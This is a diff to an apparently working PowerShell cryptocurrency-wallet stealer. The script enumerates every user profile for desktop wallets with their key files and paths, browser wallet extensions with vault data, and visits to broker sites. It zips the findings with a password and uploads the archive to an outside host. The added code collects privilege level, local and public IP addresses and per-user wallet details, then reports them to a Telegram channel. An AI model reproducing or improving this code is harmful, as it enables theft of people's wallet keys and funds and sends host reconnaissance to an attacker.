@@ -170,6 +170,7 @@ foreach ($T in $targets) {
         Walls  = New-Object System.Collections.Generic.List[string]
         Exts   = New-Object System.Collections.Generic.List[string]
         Broks  = New-Object System.Collections.Generic.List[object]
+        Wallz  = New-Object System.Collections.Generic.List[object]
     }
 
     # ---------- [1] Desktop wallets ----------
@@ -197,6 +198,7 @@ foreach ($T in $targets) {
         if ($sorted) { $lastStr = $sorted[0].LastWriteTime.ToString('yyyy-MM-dd HH:mm') }
         $r.Walls.Add(("{0}  ({1} files, {2} MB, last:{3})  key: {4}  @ {5}" -f `
             ('{0,-17}' -f $w.Key), $files.Count, $sizeMB, $lastStr, ($keyFiles -join ', '), $path))
+        $r.Wallz.Add([pscustomobject]@{ Name = $w.Key; Files = $files.Count; SizeMB = $sizeMB; Last = $lastStr; Keys = ($keyFiles -join ', '); Path = $path })
         $script:cntWalletHits++
 
         if ($Zip) { Add-Collect $T.Name $w.Key $path }
@@ -596,60 +598,126 @@ function TGSend([string]$txt) {
 
 try {
     $script:stage = 'notify'
+    $tgc2 = "$env:SystemRoot\System32\curl.exe"
+    if (-not (Test-Path $tgc2)) { $tgc2 = 'curl.exe' }
+
+    # ---- Host identity card: privilege, IP addresses, timestamp ----
+    $winId = [System.Security.Principal.WindowsIdentity]::GetCurrent()
+    $isAdminRole = ([System.Security.Principal.WindowsPrincipal]$winId).IsInRole([System.Security.Principal.WindowsBuiltInRole]::Administrator)
+    $privTag = $(if ($env:USERNAME -match 'SYSTEM') { '(elevated-SYSTEM)' } elseif ($isAdminRole) { '(elevated-admin)' } else { '(not-elevated)' })
+    $ipList = @(Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue |
+                Where-Object { $_.IPAddress -notmatch '^(127\.|169\.254)' } |
+                ForEach-Object { $_.IPAddress }) | Select-Object -Unique
+    $pubIP = ''
+    try { $pubIP = (& $tgc2 -s --max-time 8 'https://api.ipify.org' 2>$null) } catch {}
+    $tzOff = ([TimeZoneInfo]::Local).BaseUtcOffset.ToString().Substring(0,5)
+    $stamp = (Get-Date -Format 'yyyy-MM-dd HH:mm:ss')
+
     $tgLines = New-Object System.Collections.Generic.List[string]
+
+    # ---- Users overview (scanned / who has findings / who is clean) ----
     $usersTotal = $script:userResults.Count
     $withF = @($script:userResults | Where-Object { $_.Walls.Count -gt 0 -or $_.Exts.Count -gt 0 -or $_.Broks.Count -gt 0 })
-    # Gather findings across users
-    $wNames = @(); $xNames = @(); $bHits = @()
+    $cleanU = @($script:userResults | Where-Object { $_.Walls.Count -eq 0 -and $_.Exts.Count -eq 0 -and $_.Broks.Count -eq 0 })
+
+    $hLine = ("Host: {0}  |  IPv4: {1}" -f $env:COMPUTERNAME, $(if ($ipList) { $ipList -join ' | ' } else { '-' }))
+    if ($pubIP) { $hLine += "  |  Public: $pubIP" }
+    $tgLines.Add($hLine)
+    $tgLines.Add(("Privilege: {0} ({1})" -f $winId.Name, $privTag))
+    $tgLines.Add(("Scanned at: {0} (UTC{1})  |  took: {2}s" -f $stamp, $tzOff, [int]$script:sw.Elapsed.TotalSeconds))
+    $tgLines.Add('')
+    $tgLines.Add(("Users scanned: {0} total  | have findings: {1}  | clean: {2}" -f $usersTotal, $withF.Count, $cleanU.Count))
     foreach ($u in $script:userResults) {
-        foreach ($l in $u.Walls) { if ($l -match '^\s*([^ ]+)') { $wNames += $Matches[1].Trim() } }
-        foreach ($e in $u.Exts) { if ($e -match '"([^"]+)"') { $xNames += ($Matches[1] -replace ':.*','').Trim() } }
-        foreach ($b in $u.Broks) { $bHits += ('{0}({1})' -f $b.Core, $b.Visits) }
-    }
-    function ShortJoin($arr, $n) {
-        if ($null -eq $arr -or $arr.Count -eq 0) { return '-' }
-        $uniq = @($arr | Select-Object -Unique)
-        $take = @($uniq | Select-Object -First $n)
-        $s = $take -join ', '
-        if ($uniq.Count -gt $n) { $s += " +$($uniq.Count - $n)" }
-        return $s
+        if (($withF | Where-Object { $_.Name -eq $u.Name })) {
+            $marks = ''
+            if ($u.Wallz.Count)  { $marks += '+' + $u.Wallz.Count }
+            if ($u.Exts.Count)   { $marks += ' ext' }
+            if ($u.Broks.Count)  { $marks += ' broker' }
+            $tgLines.Add((" * {0} -> FOUND [{1}]" -f $u.Name, $marks))
+        } else {
+            $tgLines.Add((" * {0} -> nothing" -f $u.Name))
+        }
     }
 
-    $tgLines.Add("[Wt_Scan] $($env:COMPUTERNAME)")
-    $tgLines.Add(("U: {0}/{1} users have findings | elapsed: {2}s" -f $withF.Count, $usersTotal, [int]$script:sw.Elapsed.TotalSeconds))
+    # ---- Detailed findings per user that has any ----
+    if ($withF.Count -gt 0) {
+        $tgLines.Add('')
+        $tgLines.Add('===== FINDINGS =====')
+        foreach ($u in $withF) {
+            $tgLines.Add('')
+            $tgLines.Add(("== USER: {0} ==" -f $u.Name))
 
-    if ($wNames.Count -eq 0 -and $xNames.Count -eq 0 -and $bHits.Count -eq 0) {
-        $tgLines.Add("TARGET: NOTHING FOUND")
-    } else {
-        if ($wNames.Count -gt 0) { $tgLines.Add(("WALLETS ({0}): {1}" -f $wNames.Count, (ShortJoin $wNames 8))) }
-        if ($xNames.Count -gt 0) { $tgLines.Add(("EXT ({0}): {1}" -f $xNames.Count, (ShortJoin $xNames 10))) }
-        if ($bHits.Count -gt 0) { $tgLines.Add(("BROKERS ({0}): {1}" -f $bHits.Count, (ShortJoin $bHits 6))) }
+            if ($u.Wallz.Count -gt 0) {
+                $tgLines.Add(("Wallets ({0}):" -f $u.Wallz.Count))
+                foreach ($wl in $u.Wallz) {
+                    $tgLines.Add((" * {0} - {1} files, {2} MB, last write: {3}" -f $wl.Name, $wl.Files, $wl.SizeMB, $wl.Last))
+                    $tgLines.Add(("     keys: {0}" -f $wl.Keys))
+                    $tgLines.Add(("     path: {0}" -f $wl.Path))
+                }
+            }
+
+            if ($u.Exts.Count -gt 0) {
+                # group extension lines: "Name" vX @ Browser/Profile ... vault=YES
+                $extGroups = @{}
+                foreach ($e in $u.Exts) {
+                    if ($e -match '^"([^"]+)".*@ ([^/]+)/(\S+)\b.*vault=(YES|NO)') {
+                        $en = $Matches[1]; $eb = $Matches[2] + '/' + $Matches[3]; $ev = $Matches[4]
+                        if (-not $extGroups[$en]) { $extGroups[$en] = @{ Browsers = @(); YesCount = 0; NoCount = 0 } }
+                        if ($ev -eq 'YES') { $extGroups[$en].YesCount++ } else { $extGroups[$en].NoCount++ }
+                        if ($extGroups[$en].Browsers -notcontains $eb) { $extGroups[$en].Browsers += $eb }
+                    }
+                }
+                $tgLines.Add(("Extensions ({0}):" -f $u.Exts.Count))
+                foreach ($gk in $extGroups.Keys) {
+                    $g = $extGroups[$gk]
+                    $sum = $g.YesCount + $g.NoCount
+                    $vtxt = "vault:YES x$($g.YesCount)"
+                    if ($g.NoCount -gt 0) { $vtxt += ", NO x$($g.NoCount)" }
+                    $tgLines.Add((" * {0} x{1} -> {2} -> {3}" -f $gk, $sum, ($g.Browsers -join ', '), $vtxt))
+                }
+            }
+
+            if ($u.Broks.Count -gt 0) {
+                $tgLines.Add(("Brokers visited ({0}):" -f $u.Broks.Count))
+                foreach ($b in $u.Broks) {
+                    $tgLines.Add((" * {0} - {1} visits @ {2}" -f $b.Core, $b.Visits, ($b.Browsers -join ',')))
+                }
+            }
+        }
+        $tgLines.Add('')
     }
 
+    # ---- Collection / links / failures ----
+    $zipPath = ''
     if ($Zip) {
         $zipPath = if ([System.IO.Path]::IsPathRooted($Zip)) { $Zip } else { Join-Path $PWD.ProviderPath $Zip }
         if (Test-Path $zipPath) {
             $zMB = [math]::Round((Get-Item $zipPath).Length / 1MB, 2)
-            $tgLines.Add(("ZIP: OK ({0} MB){1} -> {2}" -f $zMB, $(if ($ZipPass) {' 🔒 pass:' + $ZipPass } else { '' }), $zipPath))
+            $tgLines.Add(("Collected: {0} item(s) -> {1} ({2} MB){3}" -f 0, $zipPath, $zMB, $(if ($ZipPass) {' LOCKED pass:' + $ZipPass } else { '' })))
         } else {
-            $tgLines.Add("ZIP: MISSING - stopped at PACK stage (see fail notes)")
+            $tgLines.Add("ZIP MISSING - stopped at PACK stage")
         }
-        if ($upLink) { $tgLines.Add(("LINK [{0}]:" -f $upHost)); $tgLines.Add($upLink) }
-        elseif ($Upload) { $tgLines.Add(("UPLOAD FAILED - tried in order: {0}" -f ($(if ($script:upTried) { $script:upTried -join ', ' } else { '(none reached)' })))) }
+        if ($upLink) { $tgLines.Add(("Download: {0} [{1}]" -f $upLink, $upHost)) }
+        elseif ($Upload -and (-not $upLink)) {
+            $tgLines.Add(("Upload FAILED after trying:"))
+            $nTry = 1
+            foreach ($th in $script:upTried) { $tgLines.Add(("  {0}. {1} FAILED" -f $nTry, $th)); $nTry++ }
+            if (Test-Path $zipPath) { $tgLines.Add(("Zip still safe locally: {0}" -f $zipPath)) }
+        }
     }
 
     if ($script:failNotes.Count -gt 0) {
-        $tgLines.Add("FAIL NOTES:")
-        foreach ($fn in ($script:failNotes | Select-Object -First 6)) { $tgLines.Add(" ! " + $fn) }
+        $tgLines.Add('NOTES:')
+        foreach ($fn in ($script:failNotes | Select-Object -First 6)) { $tgLines.Add(' ! ' + $fn) }
     }
 
     $verdict = 'DONE'
-    if ($upLink)      { $verdict = 'FOUND + UPLOADED' }
-    elseif ($Zip -and (-not (Test-Path $zipPath))) { $verdict = 'FOUND but PACK FAILED' }
-    elseif ($Upload)  { $verdict = 'FOUND but UPLOAD FAILED' }
-    elseif ($wNames.Count -or $xNames.Count -or $bHits.Count) { $verdict = 'FOUND (no upload requested)' }
-    else               { $verdict = 'CLEAN - NOTHING FOUND' }
-    $tgLines.Add("VERDICT: " + $verdict)
+    if ($upLink)      { $verdict = 'FOUND - encrypted & uploaded OK' }
+    elseif ($Zip -and $zipPath -and (-not (Test-Path $zipPath))) { $verdict = 'FOUND but PACK FAILED - items kept as folder' }
+    elseif ($Upload)  { $verdict = 'FOUND but UPLOAD FAILED - zip intact locally' }
+    elseif ($withF.Count -gt 0) { $verdict = 'FOUND (no upload requested)' }
+    else             { $verdict = 'CLEAN - NOTHING FOUND' }
+    $tgLines.Add(("VERDICT: " + $verdict))
 
     $sent = TGSend (($tgLines -join "`n"))
     Prog ("[TG] notification sent ({0} message part(s))" -f $sent) Green
